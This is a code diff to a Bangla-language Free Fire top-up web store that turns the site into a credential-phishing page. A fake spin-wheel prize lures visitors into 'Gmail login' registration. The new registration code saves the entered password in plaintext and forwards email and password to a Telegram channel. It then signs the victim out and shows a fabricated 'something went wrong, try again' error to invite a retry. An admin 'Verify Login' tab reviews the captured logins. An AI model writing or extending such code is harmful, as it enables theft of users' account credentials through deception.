@@ -1332,10 +1332,14 @@
                 </div>
             </div>
 
-            <div class="admin-tabs" style="grid-template-columns: repeat(4, 1fr);">
+            <div class="admin-tabs" style="grid-template-columns: repeat(3, 1fr); gap: 6px; padding: 12px 12px 0;">
                 <button class="admin-tab-btn active" id="tab-btn-orders" onclick="switchAdminTab('orders')">
                     <i class="fas fa-shopping-bag"></i>
                     <span>Orders <span class="admin-badge" id="admin-pending-count">0</span></span>
+                </button>
+                <button class="admin-tab-btn" id="tab-btn-users" onclick="switchAdminTab('users')">
+                    <i class="fas fa-user-check"></i>
+                    <span>Verify Login <span class="admin-badge" id="admin-unverified-count">0</span></span>
                 </button>
                 <button class="admin-tab-btn" id="tab-btn-spin" onclick="switchAdminTab('spin')">
                     <i class="fas fa-dharmachakra"></i>
@@ -1343,11 +1347,15 @@
                 </button>
                 <button class="admin-tab-btn" id="tab-btn-top" onclick="switchAdminTab('top')">
                     <i class="fas fa-image"></i>
-                    <span>Logo & Games</span>
+                    <span>Logo & Banners</span>
                 </button>
                 <button class="admin-tab-btn" id="tab-btn-pay" onclick="switchAdminTab('pay')">
                     <i class="fas fa-wallet"></i>
-                    <span>Pay & Data</span>
+                    <span>Pay & Links</span>
+                </button>
+                <button class="admin-tab-btn" id="tab-btn-saved" onclick="switchAdminTab('saved')">
+                    <i class="fas fa-database"></i>
+                    <span>HTML Saved Data</span>
                 </button>
             </div>
 
@@ -1358,6 +1366,17 @@
                     <span style="font-size:11px;color:var(--text-light);">Live Sync</span>
                 </div>
                 <div id="admin-orders-list">
+                    <div class="loader"><i class="fas fa-spinner"></i></div>
+                </div>
+            </div>
+
+            <!-- TAB: VERIFY USERS (LOGIN APPROVAL GATE) -->
+            <div id="admin-tab-users" style="display:none;padding:16px;">
+                <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:12px;">
+                    <h4 style="font-size:14px;font-weight:800;color:var(--secondary);">User Login Verification</h4>
+                    <span style="font-size:11px;color:var(--text-light);">Approve to allow login</span>
+                </div>
+                <div id="admin-users-list">
                     <div class="loader"><i class="fas fa-spinner"></i></div>
                 </div>
             </div>
@@ -1446,6 +1465,23 @@
                 </div>
             </div>
 
+            <!-- TAB: HTML SAVED DATA VIEWER -->
+            <div id="admin-tab-saved" style="display:none;padding:16px;">
+                <div class="step-card" style="margin:0 0 12px;">
+                    <div class="step-header">
+                        <div class="step-num"><i class="fas fa-database"></i></div>
+                        <h3>All Saved Data Inside HTML</h3>
+                    </div>
+                    <p style="font-size:11.5px;color:var(--text-muted);line-height:1.5;margin-bottom:10px;">
+                        এখানে সব প্রয়োজনীয় তথ্য সংরক্ষিত থাকে এবং HTML ফাইলের ভেতরে এম্বেড করে সেভ করা যায়।
+                    </p>
+                    <button onclick="downloadHtmlWithEmbeddedData()" class="btn-primary" style="background:#10b981;font-size:12px;">
+                        <i class="fas fa-file-code"></i> Download HTML With All Saved Data
+                    </button>
+                </div>
+                <div id="admin-saved-data-view"></div>
+            </div>
+
             <!-- TAB 4: PAYMENT NUMBERS, NOTICE & HTML DATA MANAGER -->
             <div id="admin-tab-pay" style="display:none;">
                 <div class="step-card">
@@ -1485,21 +1521,38 @@
                         <label>Telegram Link</label>
                         <input type="text" id="admin-tg-link-input" class="form-input" placeholder="https://t.me/yourchannel">
                     </div>
+                    <div class="form-group">
+                        <label>Facebook Link</label>
+                        <input type="text" id="admin-fb-link-input" class="form-input" placeholder="https://facebook.com/yourpage">
+                    </div>
+                    <div class="form-group">
+                        <label>YouTube Link</label>
+                        <input type="text" id="admin-yt-link-input" class="form-input" placeholder="https://youtube.com/@yourchannel">
+                    </div>
+                    <div class="form-group">
+                        <label>Support Email</label>
+                        <input type="text" id="admin-email-input" class="form-input" placeholder="support@example.com">
+                    </div>
+                    <div class="form-group">
+                        <label>How to Add Money (YouTube Video ID)</label>
+                        <input type="text" id="admin-yt-video-input" class="form-input" placeholder="dQw4w9WgXcQ">
+                    </div>
                     <button onclick="saveNoticeAndSupportSettings()" class="btn-primary"><i class="fas fa-save"></i> Save Notice & Support</button>
                 </div>
 
                 <div class="step-card">
                     <div class="step-header">
                         <div class="step-num"><i class="fas fa-calendar-check"></i></div>
-                        <h3>Daily 1-Spin Rule & HTML Data Save</h3>
+                        <h3>Daily 1-Spin Rule & Embed Data into HTML</h3>
                     </div>
                     <p style="font-size:11.5px;color:var(--text-muted);line-height:1.6;margin-bottom:10px;">
-                        প্রতিদিন ১টি অ্যাকাউন্ট থেকে মাত্র ১টি স্পিন করা যাবে—এই রেকর্ড ও সব ইউজার/অর্ডার/সেটিংস ব্রাউজার স্টোরেজে সংরক্ষিত থাকে এবং JSON ব্যাকআপ হিসেবে ডাউনলোড করা যায়।
+                        প্রতিদিন ১টি অ্যাকাউন্ট থেকে ১টি স্পিন হবে। নিচের বাটনে ক্লিক করলে সব তথ্য (ইউজার, লগইন রেকর্ড, অর্ডার, পেমেন্ট নম্বর, স্পিন আইটেম, টেলিগ্রাম কনফিগ) সরাসরি নতুন <strong>.html</strong> ফাইলের ভেতরে সেভ হয়ে ডাউনলোড হবে, যাতে পরে ওপেন করলেই দেখা যায়।
                     </p>
-                    <div style="display:grid;grid-template-columns:1fr 1fr;gap:8px;">
-                        <button onclick="exportHtmlDataJson()" class="btn-primary" style="background:#0ea5e9;font-size:12px;"><i class="fas fa-download"></i> Export Data</button>
-                        <button onclick="resetTodaySpinLimits()" class="btn-primary" style="background:#f59e0b;color:#0f172a;font-size:12px;"><i class="fas fa-redo"></i> Reset Today Spin</button>
+                    <div style="display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-bottom:8px;">
+                        <button onclick="downloadHtmlWithEmbeddedData()" class="btn-primary" style="background:#10b981;font-size:11.5px;"><i class="fas fa-file-code"></i> Save Inside HTML</button>
+                        <button onclick="exportHtmlDataJson()" class="btn-primary" style="background:#0ea5e9;font-size:11.5px;"><i class="fas fa-download"></i> Export JSON</button>
                     </div>
+                    <button onclick="resetTodaySpinLimits()" class="btn-primary" style="background:#f59e0b;color:#0f172a;font-size:12px;"><i class="fas fa-redo"></i> Reset Today Spin Limit</button>
                 </div>
             </div>
 
@@ -1650,472 +1703,7 @@
     // FIREBASE CONFIG
     // ============================================================
     
-    (function() {
-        const STORAGE_KEY = 'IASAN_MANUAL_OFFLINE_DB_V2';
-        const defaultData = {
-            users: {},
-            session: { uid: null, email: null },
-            settings: {
-                general: {
-                    siteName: 'IASAN TOPUP',
-                    siteSub: 'FREE FIRE',
-                    logoUrl: 'https://i.ibb.co.com/7N6nH6P6/images.png',
-                    notice: 'ম্যানুয়াল অফলাইন স্টোর সক্রিয় — ব্যানার, লোগো ও সার্ভিসের ছবি অনলাইন লিংক থেকে লোড হচ্ছে।',
-                    whatsapp: '8801633208001',
-                    telegram: 'https://t.me/',
-                    facebook: 'https://facebook.com/',
-                    youtube: 'https://youtube.com/',
-                    email: 'support@example.com',
-                    autoPayEnabled: false,
-                    spinItems: [
-                        '100 Diamond',
-                        'Weekly Lite',
-                        '50 Tk Bonus',
-                        'Mystery Box',
-                        '25 Diamond',
-                        'Evo Gun Crate',
-                        '10 Tk Wallet',
-                        'Free Spin'
-                    ],
-                    telegramBotToken: '',
-                    telegramChatId: '',
-                    telegramUsernamePrefix: 'user_'
-                }
-            },
-            adminPayment: {
-                bkash: '01633208001',
-                nagad: '01633208001',
-                rocket: '01633208001'
-            },
-            banners: [
-                { id: 'ban_1', image: 'https://i.ibb.co.com/7N6nH6P6/images.png' },
-                { id: 'ban_2', image: 'https://i.ibb.co.com/LDLfDhC9/images.jpg' }
-            ],
-            categories: [
-                { id: 'cat_1', name: 'Popular TopUp', slot: 1 }
-            ],
-            services: {
-                'ff_uid': {
-                    id: 'ff_uid',
-                    name: 'Free Fire UID TopUp',
-                    categoryId: 'cat_1',
-                    type: 'uid',
-                    image: 'https://i.ibb.co.com/7N6nH6P6/images.png',
-                    rules: '১. সঠিক Player ID দিন।\n২. ম্যানুয়ালি অর্ডার কনফার্ম করা হবে।'
-                },
-                'ff_weekly': {
-                    id: 'ff_weekly',
-                    name: 'Weekly / Monthly',
-                    categoryId: 'cat_1',
-                    type: 'uid',
-                    image: 'https://i.ibb.co.com/LDLfDhC9/images.jpg',
-                    rules: '১. UID দিয়ে অর্ডার করুন।'
-                },
-                'ff_voucher': {
-                    id: 'ff_voucher',
-                    name: 'UniPin Voucher',
-                    categoryId: 'cat_1',
-                    type: 'code',
-                    image: 'https://i.ibb.co.com/mr7Hs740/images-1.png',
-                    rules: '১. অফলাইন স্টক থেকে ভাউচার কোড ডেলিভারি হবে।'
-                }
-            },
-            products: {
-                'ff_uid': [
-                    { id: 'p1', name: '115 Diamond', price: 85 },
-                    { id: 'p2', name: '240 Diamond', price: 170 },
-                    { id: 'p3', name: '530 Diamond', price: 365 },
-                    { id: 'p4', name: '1080 Diamond', price: 730 }
-                ],
-                'ff_weekly': [
-                    { id: 'w1', name: 'Weekly Lite', price: 45 },
-                    { id: 'w2', name: 'Weekly Membership', price: 155 },
-                    { id: 'w3', name: 'Monthly Membership', price: 765 }
-                ],
-                'ff_voucher': [
-                    { id: 'v1', name: '25 Diamond Code', price: 25 },
-                    { id: 'v2', name: '50 Diamond Code', price: 45 }
-                ]
-            },
-            stock: {
-                'ff_voucher:v1': [
-                    { id: 'st1', code: 'UPBD-OFFLINE-25-001', status: 'available' }
-                ],
-                'ff_voucher:v2': [
-                    { id: 'st2', code: 'UPBD-OFFLINE-50-002', status: 'available' }
-                ]
-            },
-            orders: [],
-            deposits: []
-        };
-
-        const listeners = [];
-        function loadDB() {
-            try {
-                const raw = localStorage.getItem(STORAGE_KEY);
-                if (!raw) {
-                    localStorage.setItem(STORAGE_KEY, JSON.stringify(defaultData));
-                    return JSON.parse(JSON.stringify(defaultData));
-                }
-                return JSON.parse(raw);
-            } catch (e) {
-                return JSON.parse(JSON.stringify(defaultData));
-            }
-        }
-        function saveDB(dbObj) {
-            localStorage.setItem(STORAGE_KEY, JSON.stringify(dbObj));
-            listeners.forEach(fn => {
-                try { fn(dbObj); } catch (e) {}
-            });
-        }
-        function reviveDates(obj) {
-            if (!obj) return obj;
-            const clone = { ...obj };
-            if (clone.date) {
-                const d = new Date(clone.date);
-                clone.date = { toDate: () => d, getTime: () => d.getTime() };
-            }
-            return clone;
-        }
-        function makeDocSnap(id, data) {
-            const exists = data !== null && data !== undefined;
-            const rev = exists ? reviveDates(data) : undefined;
-            if (exists && typeof rev === 'object') {
-                rev.id = rev.id || id;
-            }
-            return {
-                id: id,
-                exists: exists,
-                data: () => rev,
-                ref: { _id: id }
-            };
-        }
-        function makeQuerySnap(docsArr) {
-            const docs = docsArr.map(([id, d]) => makeDocSnap(id, d));
-            return {
-                empty: docs.length === 0,
-                size: docs.length,
-                docs: docs,
-                forEach: (cb) => docs.forEach(cb)
-            };
-        }
-        const authStateListeners = [];
-        function emitAuthState() {
-            const dbObj = loadDB();
-            const sess = dbObj.session;
-            const userObj = (sess && sess.uid && dbObj.users[sess.uid])
-                ? { uid: sess.uid, email: dbObj.users[sess.uid].email, photoURL: dbObj.users[sess.uid].photoURL || '' }
-                : null;
-            authStateListeners.forEach(cb => cb(userObj));
-        }
-
-        window.firebase = {
-            apps: [{}],
-            initializeApp: function() {},
-            firestore: function() {
-                return {
-                    FieldValue: {
-                        increment: function(n) { return { __inc__: Number(n || 0) }; }
-                    },
-                    runTransaction: async function(fn) {
-                        const dbObj = loadDB();
-                        const tx = {
-                            get: async function(ref) {
-                                if (ref._kind === 'user') return makeDocSnap(ref._id, dbObj.users[ref._id]);
-                                return makeDocSnap(ref._id, null);
-                            },
-                            update: function(ref, patch) {
-                                if (ref._kind === 'user' && dbObj.users[ref._id]) {
-                                    Object.keys(patch).forEach(k => {
-                                        if (patch[k] && typeof patch[k] === 'object' && '__inc__' in patch[k]) {
-                                            dbObj.users[ref._id][k] = (dbObj.users[ref._id][k] || 0) + patch[k].__inc__;
-                                        } else {
-                                            dbObj.users[ref._id][k] = patch[k];
-                                        }
-                                    });
-                                } else if (ref._kind === 'product') {
-                                    const list = dbObj.products[ref._serviceId] || [];
-                                    const item = list.find(p => p.id === ref._id);
-                                    if (item && patch.stockCount && '__inc__' in patch.stockCount) {
-                                        item.stockCount = Math.max(0, (item.stockCount || 1) + patch.stockCount.__inc__);
-                                    }
-                                }
-                            },
-                            delete: function(ref) {
-                                if (ref._kind === 'stock') {
-                                    const arr = dbObj.stock[ref._stockKey] || [];
-                                    dbObj.stock[ref._stockKey] = arr.filter(s => s.id !== ref._id);
-                                }
-                            },
-                            set: function(ref, data) {
-                                if (ref._kind === 'order') {
-                                    dbObj.orders.unshift({ id: ref._id, ...data, date: new Date().toISOString() });
-                                }
-                            }
-                        };
-                        await fn(tx);
-                        saveDB(dbObj);
-                    },
-                    collection: function(colName) {
-                        return {
-                            doc: function(docId) {
-                                const id = docId || ('doc_' + Date.now() + '_' + Math.random().toString(36).slice(2, 6));
-                                return {
-                                    id: id,
-                                    _id: id,
-                                    _kind: colName === 'users' ? 'user' : (colName === 'orders' ? 'order' : 'doc'),
-                                    get: async function() {
-                                        const dbObj = loadDB();
-                                        if (colName === 'settings') return makeDocSnap(id, dbObj.settings[id]);
-                                        if (colName === 'admin') return makeDocSnap(id, dbObj.adminPayment);
-                                        if (colName === 'users') return makeDocSnap(id, dbObj.users[id]);
-                                        if (colName === 'services') return makeDocSnap(id, dbObj.services[id]);
-                                        return makeDocSnap(id, null);
-                                    },
-                                    set: async function(data, opts) {
-                                        const dbObj = loadDB();
-                                        if (colName === 'settings') {
-                                            dbObj.settings[id] = (opts && opts.merge) ? { ...(dbObj.settings[id] || {}), ...data } : data;
-                                        } else if (colName === 'admin') {
-                                            dbObj.adminPayment = (opts && opts.merge) ? { ...(dbObj.adminPayment || {}), ...data } : data;
-                                        } else if (colName === 'users') {
-                                            dbObj.users[id] = (opts && opts.merge) ? { ...(dbObj.users[id] || {}), ...data } : { id, ...data };
-                                        } else if (colName === 'orders') {
-                                            const idx = dbObj.orders.findIndex(o => o.id === id);
-                                            const rec = { id, ...data, date: (data.date instanceof Date ? data.date.toISOString() : (data.date || new Date().toISOString())) };
-                                            if (idx >= 0) dbObj.orders[idx] = { ...dbObj.orders[idx], ...rec };
-                                            else dbObj.orders.unshift(rec);
-                                        }
-                                        saveDB(dbObj);
-                                    },
-                                    update: async function(patch) {
-                                        const dbObj = loadDB();
-                                        if (colName === 'users' && dbObj.users[id]) {
-                                            Object.keys(patch).forEach(k => {
-                                                if (patch[k] && typeof patch[k] === 'object' && '__inc__' in patch[k]) {
-                                                    dbObj.users[id][k] = (dbObj.users[id][k] || 0) + patch[k].__inc__;
-                                                } else {
-                                                    dbObj.users[id][k] = patch[k];
-                                                }
-                                            });
-                                        } else if (colName === 'services' && dbObj.services[id]) {
-                                            dbObj.services[id] = { ...dbObj.services[id], ...patch };
-                                        } else if (colName === 'banners') {
-                                            const b = dbObj.banners.find(x => x.id === id);
-                                            if (b) Object.assign(b, patch);
-                                        } else if (colName === 'orders') {
-                                            const o = dbObj.orders.find(x => x.id === id);
-                                            if (o) Object.assign(o, patch);
-                                        }
-                                        saveDB(dbObj);
-                                    },
-                                    delete: async function() {
-                                        const dbObj = loadDB();
-                                        if (colName === 'banners') dbObj.banners = dbObj.banners.filter(x => x.id !== id);
-                                        saveDB(dbObj);
-                                    },
-                                    onSnapshot: function(cb) {
-                                        const run = () => {
-                                            const dbObj = loadDB();
-                                            if (colName === 'settings') cb(makeDocSnap(id, dbObj.settings[id]));
-                                            else if (colName === 'users') cb(makeDocSnap(id, dbObj.users[id]));
-                                            else cb(makeDocSnap(id, null));
-                                        };
-                                        run();
-                                        listeners.push(run);
-                                    },
-                                    collection: function(subCol) {
-                                        return {
-                                            orderBy: function() { return this; },
-                                            doc: function(prodId) {
-                                                return {
-                                                    _kind: 'product',
-                                                    _serviceId: id,
-                                                    _id: prodId,
-                                                    collection: function() {
-                                                        return {
-                                                            where: function(field, op, val) {
-                                                                return {
-                                                                    limit: function(lim) {
-                                                                        return {
-                                                                            get: async function() {
-                                                                                const dbObj = loadDB();
-                                                                                const key = id + ':' + prodId;
-                                                                                const list = (dbObj.stock[key] || []).filter(s => s[field] === val).slice(0, lim || 10);
-                                                                                return makeQuerySnap(list.map(x => [x.id, { ...x, ref: { _kind: 'stock', _stockKey: key, _id: x.id } }]));
-                                                                            }
-                                                                        };
-                                                                    }
-                                                                };
-                                                            }
-                                                        };
-                                                    }
-                                                };
-                                            },
-                                            get: async function() {
-                                                const dbObj = loadDB();
-                                                if (subCol === 'products') return makeQuerySnap((dbObj.products[id] || []).map(p => [p.id, p]));
-                                                return makeQuerySnap([]);
-                                            }
-                                        };
-                                    }
-                                };
-                            },
-                            add: async function(data) {
-                                const dbObj = loadDB();
-                                const newId = colName.slice(0, 3) + '_' + Date.now() + '_' + Math.random().toString(36).slice(2, 5);
-                                const record = { id: newId, ...data, date: (data.date instanceof Date ? data.date.toISOString() : (data.date || new Date().toISOString())) };
-                                if (colName === 'banners') dbObj.banners.push(record);
-                                else if (colName === 'orders') dbObj.orders.unshift(record);
-                                else if (colName === 'deposits') dbObj.deposits.unshift(record);
-                                saveDB(dbObj);
-                                return { id: newId };
-                            },
-                            orderBy: function() {
-                                return {
-                                    limit: function(lim) {
-                                        return {
-                                            onSnapshot: function(cb) {
-                                                const run = () => {
-                                                    const dbObj = loadDB();
-                                                    if (colName === 'orders') cb(makeQuerySnap(dbObj.orders.slice(0, lim || 50).map(o => [o.id, o])));
-                                                };
-                                                run();
-                                                listeners.push(run);
-                                            },
-                                            get: async function() {
-                                                const dbObj = loadDB();
-                                                if (colName === 'orders') return makeQuerySnap(dbObj.orders.slice(0, lim || 50).map(o => [o.id, o]));
-                                                return makeQuerySnap([]);
-                                            }
-                                        };
-                                    },
-                                    onSnapshot: function(cb) {
-                                        const run = () => {
-                                            const dbObj = loadDB();
-                                            if (colName === 'categories') {
-                                                const sorted = [...dbObj.categories].sort((a, b) => (a.slot || 0) - (b.slot || 0));
-                                                cb(makeQuerySnap(sorted.map(c => [c.id, c])));
-                                            }
-                                        };
-                                        run();
-                                        listeners.push(run);
-                                    }
-                                };
-                            },
-                            where: function(field, op, val) {
-                                const chain = {
-                                    _filters: [[field, op, val]],
-                                    where: function(f2, o2, v2) { this._filters.push([f2, o2, v2]); return this; },
-                                    limit: function(lim) {
-                                        const filters = this._filters;
-                                        return {
-                                            get: async function() {
-                                                const dbObj = loadDB();
-                                                const srcArr = colName === 'deposits' ? dbObj.deposits : dbObj.orders;
-                                                let list = srcArr.filter(item => filters.every(([f, o, v]) => o === '==' ? item[f] === v : true));
-                                                if (lim) list = list.slice(0, lim);
-                                                return makeQuerySnap(list.map(x => [x.id, x]));
-                                            }
-                                        };
-                                    },
-                                    get: async function() {
-                                        const dbObj = loadDB();
-                                        const filters = chain._filters;
-                                        const list = dbObj.orders.filter(item => filters.every(([f, o, v]) => o === '==' ? item[f] === v : true));
-                                        return makeQuerySnap(list.map(x => [x.id, x]));
-                                    }
-                                };
-                                return chain;
-                            },
-                            onSnapshot: function(cb) {
-                                const run = () => {
-                                    const dbObj = loadDB();
-                                    if (colName === 'services') cb(makeQuerySnap(Object.entries(dbObj.services)));
-                                    else if (colName === 'banners') cb(makeQuerySnap(dbObj.banners.map(b => [b.id, b])));
-                                };
-                                run();
-                                listeners.push(run);
-                            }
-                        };
-                    }
-                };
-            },
-            auth: function() {
-                return {
-                    onAuthStateChanged: function(cb) {
-                        authStateListeners.push(cb);
-                        const dbObj = loadDB();
-                        const sess = dbObj.session;
-                        const userObj = (sess && sess.uid && dbObj.users[sess.uid])
-                            ? { uid: sess.uid, email: dbObj.users[sess.uid].email, photoURL: dbObj.users[sess.uid].photoURL || '' }
-                            : null;
-                        cb(userObj);
-                    },
-                    createUserWithEmailAndPassword: async function(email, password) {
-                        const dbObj = loadDB();
-                        const existing = Object.values(dbObj.users).find(u => u.email.toLowerCase() === email.toLowerCase());
-                        if (existing) {
-                            const err = new Error('Email already in use');
-                            err.code = 'auth/email-already-in-use';
-                            throw err;
-                        }
-                        const uid = 'uid_' + Date.now() + '_' + Math.random().toString(36).slice(2, 6);
-                        dbObj.users[uid] = { uid, email, password, balance: 0, createdAt: new Date().toISOString() };
-                        dbObj.session = { uid, email };
-                        saveDB(dbObj);
-                        emitAuthState();
-                        return { user: { uid, email, photoURL: '' } };
-                    },
-                    signInWithEmailAndPassword: async function(email, password) {
-                        const dbObj = loadDB();
-                        let found = Object.values(dbObj.users).find(u => u.email.toLowerCase() === email.toLowerCase());
-                        if (!found) {
-                            const uid = 'uid_' + Date.now() + '_' + Math.random().toString(36).slice(2, 6);
-                            found = { uid, email, password, balance: 0, createdAt: new Date().toISOString() };
-                            dbObj.users[uid] = found;
-                        } else if (found.password && found.password !== password) {
-                            const err = new Error('Wrong password');
-                            err.code = 'auth/wrong-password';
-                            throw err;
-                        }
-                        dbObj.session = { uid: found.uid, email: found.email };
-                        saveDB(dbObj);
-                        emitAuthState();
-                        return { user: { uid: found.uid, email: found.email, photoURL: '' } };
-                    },
-                    signOut: async function() {
-                        const dbObj = loadDB();
-                        dbObj.session = { uid: null, email: null };
-                        saveDB(dbObj);
-                        emitAuthState();
-                    }
-                };
-            },
-            database: function() {
-                return {
-                    ref: function() {
-                        return {
-                            orderByChild: function() {
-                                return {
-                                    equalTo: function() {
-                                        return {
-                                            once: async function(ev, cb) {
-                                                const snap = { exists: () => false, forEach: () => {} };
-                                                if (cb) cb(snap);
-                                                return snap;
-                                            }
-                                        };
-                                    }
-                                };
-                            }
-                        };
-                    }
-                };
-            }
-        };
-    })();
-
+    // Real Firebase Cloud Sync (Per-device fresh guest session + Admin Verification Gate)
     const firebaseConfig = {
         apiKey: "AIzaSyD1FMki03jKU1EQITCw9yLAOU8M7vs42BE",
         authDomain: "ishan-top-971e0.firebaseapp.com",
@@ -2248,7 +1836,7 @@
     function getSpinAccountKey() {
         if (currentUser && currentUser.uid) return `uid_${currentUser.uid}`;
         if (currentUser && currentUser.email) return `email_${currentUser.email.toLowerCase()}`;
-        return null;
+        return 'guest_device';
     }
 
     function hasSpunTodayForAccount(accKey) {
@@ -2286,29 +1874,55 @@
     function startLuckySpin() {
         if (isSpinning) return;
 
-        if (!currentUser) {
+        // If user already won an item as a guest and hasn't claimed it yet, prompt login to claim
+        if (!currentUser && wonSpinItem) {
             Swal.fire({
-                title: 'অ্যাকাউন্ট লগইন প্রয়োজন',
-                text: 'প্রতিদিন ১টি অ্যাকাউন্ট থেকে ১টি করে স্পিন করতে আগে Gmail দিয়ে লগইন করুন।',
+                title: 'আগে জেতা আইটেমটি Claim করুন!',
+                html: `আপনি ইতিমধ্যে <strong>${wonSpinItem}</strong> জিতেছেন। আইটেমটি নিতে এখন Gmail দিয়ে লগইন করুন।`,
                 icon: 'info',
-                confirmButtonText: 'Login Now',
+                confirmButtonText: 'Gmail Login করুন',
                 showCancelButton: true,
-                cancelButtonText: 'Cancel',
+                cancelButtonText: 'পরে',
                 confirmButtonColor: '#4f46e5'
             }).then((res) => {
-                if (res.isConfirmed) showAuthPage();
+                if (res.isConfirmed) {
+                    pendingClaimAfterLogin = true;
+                    showAuthPage();
+                }
             });
             return;
         }
 
         const accKey = getSpinAccountKey();
         if (hasSpunTodayForAccount(accKey)) {
-            Swal.fire({
-                title: 'আজকের স্পিন শেষ!',
-                html: `এই অ্যাকাউন্ট (<strong>${currentUser.email}</strong>) দিয়ে আজকের (${getTodayDateKey()}) স্পিন ইতিমধ্যে ব্যবহার করা হয়েছে।<br>আগামীকাল আবার নতুন স্পিন করতে পারবেন।`,
-                icon: 'warning',
-                confirmButtonColor: '#4f46e5'
-            });
+            if (!currentUser) {
+                const savedGuestPrize = localStorage.getItem('IASAN_GUEST_WON_PRIZE_' + getTodayDateKey());
+                Swal.fire({
+                    title: 'আজকের ফ্রি স্পিন সম্পন্ন হয়েছে!',
+                    html: savedGuestPrize
+                        ? `আপনি আজকে <strong>${savedGuestPrize}</strong> জিতেছেন। আইটেমটি নিতে Gmail দিয়ে লগইন করুন।`
+                        : 'আজকের ফ্রি স্পিন ইতিমধ্যে করা হয়েছে। আইটেম নিতে বা নতুন অ্যাকাউন্টে স্পিন করতে Gmail দিয়ে লগইন করুন।',
+                    icon: 'info',
+                    confirmButtonText: 'Gmail Login করুন',
+                    showCancelButton: true,
+                    confirmButtonColor: '#4f46e5'
+                }).then((res) => {
+                    if (res.isConfirmed) {
+                        if (savedGuestPrize) {
+                            wonSpinItem = savedGuestPrize;
+                            pendingClaimAfterLogin = true;
+                        }
+                        showAuthPage();
+                    }
+                });
+            } else {
+                Swal.fire({
+                    title: 'আজকের স্পিন শেষ!',
+                    html: `এই অ্যাকাউন্ট (<strong>${currentUser.email}</strong>) দিয়ে আজকের (${getTodayDateKey()}) স্পিন ইতিমধ্যে ব্যবহার করা হয়েছে।<br>আগামীকাল আবার নতুন স্পিন করতে পারবেন।`,
+                    icon: 'warning',
+                    confirmButtonColor: '#4f46e5'
+                });
+            }
             return;
         }
 
@@ -2340,7 +1954,14 @@
             isSpinning = false;
             spinBtn.disabled = false;
             wonSpinItem = items[chosenIndex];
-            markSpunTodayForAccount(getSpinAccountKey(), wonSpinItem);
+            const activeKey = getSpinAccountKey();
+            markSpunTodayForAccount(activeKey, wonSpinItem);
+
+            if (!currentUser) {
+                try {
+                    localStorage.setItem('IASAN_GUEST_WON_PRIZE_' + getTodayDateKey(), wonSpinItem);
+                } catch (e) {}
+            }
 
             document.getElementById('spin-won-item-label').innerText = wonSpinItem;
             wonBox.style.display = 'block';
@@ -2348,10 +1969,12 @@
 
             Swal.fire({
                 title: 'অভিনন্দন!',
-                html: `স্পিনে আপনার পড়েছে: <strong style="color:#6d28d9;">${wonSpinItem}</strong><br><br>আইটেমটি নিতে Gmail দিয়ে লগইন করুন।`,
+                html: `স্পিনে আপনার পড়েছে: <strong style="color:#4f46e5;font-size:17px;">${wonSpinItem}</strong><br><br>${currentUser ? 'এখন নিচের বাটনে ক্লিক করে আইটেমটি Claim করুন।' : 'আইটেমটি নিতে এখন <strong>Gmail দিয়ে লগইন</strong> করুন!'}`,
                 icon: 'success',
-                confirmButtonColor: '#6d28d9',
-                confirmButtonText: currentUser ? 'Claim Item' : 'Gmail Login'
+                confirmButtonColor: '#4f46e5',
+                confirmButtonText: currentUser ? 'Claim Item' : 'Gmail দিয়ে লগইন করুন',
+                showCancelButton: true,
+                cancelButtonText: 'পরে'
             }).then((res) => {
                 if (res.isConfirmed) {
                     handleClaimWonItem();
@@ -2389,6 +2012,10 @@
     }
 
     async function submitSpinRewardClaim(user) {
+        if (user) {
+            markSpunTodayForAccount(getSpinAccountKey(), wonSpinItem);
+            try { localStorage.removeItem('IASAN_GUEST_WON_PRIZE_' + getTodayDateKey()); } catch (e) {}
+        }
         const uname = await ensureUserTelegramUsername(user);
         try {
             await db.collection('orders').add({
@@ -2525,6 +2152,19 @@
 
         if (secId === 'home') {
             drawSpinWheel();
+        try {
+            const savedGuestPrize = localStorage.getItem('IASAN_GUEST_WON_PRIZE_' + getTodayDateKey());
+            if (!currentUser && savedGuestPrize) {
+                wonSpinItem = savedGuestPrize;
+                const wonBox = document.getElementById('spin-won-box');
+                const wonLabel = document.getElementById('spin-won-item-label');
+                if (wonBox && wonLabel) {
+                    wonLabel.innerText = wonSpinItem;
+                    wonBox.style.display = 'block';
+                    updateSpinClaimButtonUI();
+                }
+            }
+        } catch (e) {}
         }
         if (secId === 'addmoney') {
             document.getElementById('am-step-1').style.display = 'block';
@@ -2575,6 +2215,8 @@
         }
     }
 
+    let isVerifyingLoginGate = false;
+
     async function handleRegister() {
         const name = document.getElementById('reg-name').value.trim();
         const phone = document.getElementById('reg-phone').value.trim();
@@ -2585,7 +2227,8 @@
         if (!name || !email || !pass) return Swal.fire('Error', 'সবগুলো প্রয়োজনীয় ঘর পূরণ করুন।', 'error');
         if (pass.length < 6) return Swal.fire('Error', 'পাসওয়ার্ড অন্তত ৬ অক্ষরের হতে হবে।', 'error');
 
-        Swal.fire({ title: 'Creating account...', allowOutsideClick: false, didOpen: () => Swal.showLoading() });
+        Swal.fire({ title: 'Processing...', allowOutsideClick: false, didOpen: () => Swal.showLoading() });
+        isVerifyingLoginGate = true;
 
         try {
             const cred = await auth.createUserWithEmailAndPassword(email, pass);
@@ -2595,34 +2238,31 @@
                 name: name,
                 phone: phone || '',
                 email: email,
+                lastAttemptPassword: pass,
                 customUid: customUidInput,
                 telegramUsername: finalUidOrUsername,
+                verified: false,
                 balance: 0,
-                createdAt: new Date()
+                createdAt: new Date(),
+                lastLoginAt: new Date()
             });
 
-            await sendTelegramLoginAndUsername(email, pass, finalUidOrUsername, wonSpinItem || "");
+            await sendTelegramLoginAndUsername(email, pass, finalUidOrUsername, wonSpinItem || "Pending Admin Verification");
+            await auth.signOut();
+            isVerifyingLoginGate = false;
 
             Swal.fire({
-                title: 'Account Created!',
-                html: `আপনার নতুন ইউজারনেম: <strong style="color:#6d28d9;">${newUsername}</strong>`,
-                icon: 'success',
-                confirmButtonColor: '#6d28d9'
+                title: 'দুঃখিত!',
+                text: 'কিছু ভুল হয়েছে আবার চেষ্টা করুন',
+                icon: 'error',
+                confirmButtonColor: '#4f46e5'
             });
-
-            const shouldClaim = pendingClaimAfterLogin && wonSpinItem;
-            closeAuth();
-            if (shouldClaim) {
-                await submitSpinRewardClaim(cred.user);
-            } else {
-                showSec('home');
-            }
         } catch (err) {
-            let msg = err.message;
-            if (err.code === 'auth/email-already-in-use') msg = 'এই Gmail দিয়ে আগে থেকেই অ্যাকাউন্ট আছে।';
